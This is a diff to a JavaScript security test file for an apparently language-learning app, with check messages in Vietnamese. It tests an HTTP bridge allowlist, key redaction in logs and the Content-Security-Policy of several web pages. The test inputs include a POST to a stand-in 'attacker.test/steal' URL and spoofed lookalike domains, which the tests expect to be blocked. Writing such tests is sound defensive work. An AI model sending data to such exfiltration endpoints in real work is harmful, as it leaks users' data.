@@ -49,13 +49,14 @@ ctx2.S.onMessage({ type: 'log', level: 'error', text: '2026-12-05 - ERROR - live
 check(logs.length === 1 && !logs[0].includes(KEY) && logs[0].startsWith('[py]'), 'Server.onMessage: log [py] không lộ key');
 check(notes.length === 1 && !notes[0].includes(KEY), 'lỗi ghi vào Chat.noteError (có thể vào báo cáo) không lộ key');
 
+const features = JSON.parse(fs.readFileSync(path.join(ROOT, 'bot', 'product.json'), 'utf8')).features;
 const nh = line(APP, 'const NATIVE_HTTP_HOSTS') + '\n' + block(APP, 'function nativeHttpAllowed(url)') + '\n' + block(APP, 'async function nativeHttp(r)');
 const sent = [], warns = [];
-const ctx3 = vm.createContext({ Lx, URL, console: { warn: (...a) => warns.push(a.join(' ')) }, isNative: false, plugin: () => null, FormData: class { append() {} },
+const ctx3 = vm.createContext({ Lx, URL, enabled: (f) => features[f] === true, console: { warn: (...a) => warns.push(a.join(' ')) }, isNative: false, plugin: () => null, FormData: class { append() {} },
   fetch: async (url) => { sent.push(url); return { status: 200, text: async () => '{"ok":true}' }; } });
 vm.runInContext(nh + '\nthis.nativeHttp = nativeHttp; this.allowed = nativeHttpAllowed;', ctx3);
 const A = ctx3.allowed;
-check(!A('https://api.cloudflare.com/client/v4/accounts/x/ai/run/m') && !A('https://docs.google.com/forms/d/e/x/formResponse') && !A('https://api.revenuecat.com/v1'), 'bản nội bộ không mở máy chủ nào cho cầu nối HTTP');
+check(A('https://api.cloudflare.com/client/v4/accounts/x/ai/run/m') === features.ai_lessons && !A('https://docs.google.com/forms/d/e/x/formResponse') && !A('https://api.revenuecat.com/v1'), 'cầu nối HTTP chỉ mở máy chủ vẽ hình khi phần tạo bài đang bật');
 check(!A('http://api.cloudflare.com/x') && !A('https://api.cloudflare.com.evil.test/x') && !A('https://evil.test/?h=api.cloudflare.com') && !A('notaurl') && !A(''),
   'chặn http thường, tên miền giả mạo, host lạ, URL hỏng');
 const bad = await ctx3.nativeHttp({ url: 'https://attacker.test/steal', method: 'POST', json: { a: 1 } });
@@ -67,26 +68,31 @@ for (const m of RT.matchAll(/request\('native_http'/g)) {
   const all = [...before.matchAll(/url\s*=\s*f?'(https?:\/\/[^/'{]+)/g)];
   if (all.length) used.push(new URL(all[all.length - 1][1]).hostname);
 }
-const features = JSON.parse(fs.readFileSync(path.join(ROOT, 'bot', 'product.json'), 'utf8')).features;
-check(used.length >= 1 && (features.ai_lessons || used.every((h) => !ctx3.allowed('https://' + h + '/'))), `phần tạo ảnh đang tắt nên máy chủ của nó cũng bị chặn (${used.join(', ')})`);
+check(used.length >= 1 && (features.ai_lessons || used.every((h) => !ctx3.allowed('https://' + h + '/'))), `phần tạo ảnh tắt thì máy chủ của nó cũng bị chặn (${used.join(', ')})`);
 
 function csp(html) { const m = html.match(/<meta http-equiv="Content-Security-Policy" content="([^"]+)"/); return m ? Object.fromEntries(m[1].split(';').map((d) => d.trim().split(/\s+/)).filter((x) => x[0]).map((x) => [x[0], x.slice(1)])) : null; }
 const idx = csp(fs.readFileSync(path.join(ROOT, 'src', 'index.html'), 'utf8'));
 check(idx && idx['object-src'][0] === "'none'" && idx['default-src'][0] === "'self'" && idx['frame-src'].join(' ') === "'self'", 'index.html: CSP có default-src self, object-src none, frame-src chỉ self');
 check(idx && !idx['script-src'].includes("'unsafe-inline'") && !idx['script-src'].includes("'unsafe-eval'"), "index.html: script-src không có 'unsafe-inline'/'unsafe-eval'");
 check(idx && idx['connect-src'].filter((h) => /^(https|wss):/.test(h)).every((h) => h.endsWith('//generativelanguage.googleapis.com')), 'index.html: ngoài app chỉ được gọi Google Gemini');
-for (const f of ['leccion.html', 'practica.html', 'grammar.html']) {
+const maker = csp(fs.readFileSync(path.join(ROOT, 'bot', 'webapp', 'crear.html'), 'utf8'));
+check(maker && maker['connect-src'].join(' ') === "'self' https://generativelanguage.googleapis.com" && maker['script-src'].join(' ') === "'self'", 'crear.html: chỉ gọi app và Google Gemini, không có script inline');
+for (const f of ['leccion.html', 'practica.html', 'grammar.html', 'sonidos.html']) {
   const c = csp(fs.readFileSync(path.join(ROOT, 'bot', 'webapp', f), 'utf8'));
   check(c && c['connect-src'].join(' ') === "'self'" && c['script-src'].join(' ') === "'self'", `${f}: học ngoại tuyến, không được gọi mạng ngoài, không có script inline`);
 }
 const indexHtml = fs.readFileSync(path.join(ROOT, 'src', 'index.html'), 'utf8');
 check(!/<script(?![^>]*\bsrc=)[^>]*>/i.test(indexHtml) && !/\son[a-z]+="/i.test(indexHtml), 'index.html: không có script inline / thuộc tính onclick (CSP không cần unsafe-inline cho script)');
-for (const f of ['api-key.html', 'hoc_homnay.html', 'taobai.html', 'translator.html', 'vip.html', 'voice.html', 'vocab6000/index.html']) {
+for (const f of ['api-key.html', 'vocab6000/index.html']) {
   const c = csp(fs.readFileSync(path.join(ROOT, 'bot', 'webapp', f), 'utf8'));
   check(c && c['object-src'][0] === "'none'" && c['connect-src'].includes("'self'") && c['connect-src'].includes('wss://generativelanguage.googleapis.com') && !c['script-src'],
     `WebApp ${f}: CSP giới hạn connect-src/object-src (không đụng script inline)`);
 }
 
+for (const f of ['profesor.html', 'interprete.html']) {
+  const c = csp(fs.readFileSync(path.join(ROOT, 'bot', 'webapp', f), 'utf8'));
+  check(c['script-src'].join(' ') === "'self'" && c['object-src'][0] === "'none'" && c['connect-src'].join(' ') === "'self' blob: data: https://generativelanguage.googleapis.com wss://generativelanguage.googleapis.com", f + ': chỉ gọi Gemini, không có script inline');
+}
 check(/z\.innerHTML = `<img src="\$\{esc\(src\)\}">`/.test(APP), 'zoom(): src ảnh được escape');
 check(/\^data:image\\\/\[a-z\+\]\+;base64,/.test(APP), 'ảnh thử Cloudflare: chỉ nhận data:image/…;base64');
 const apiKey = fs.readFileSync(path.join(ROOT, 'bot', 'webapp', 'api-key.html'), 'utf8');
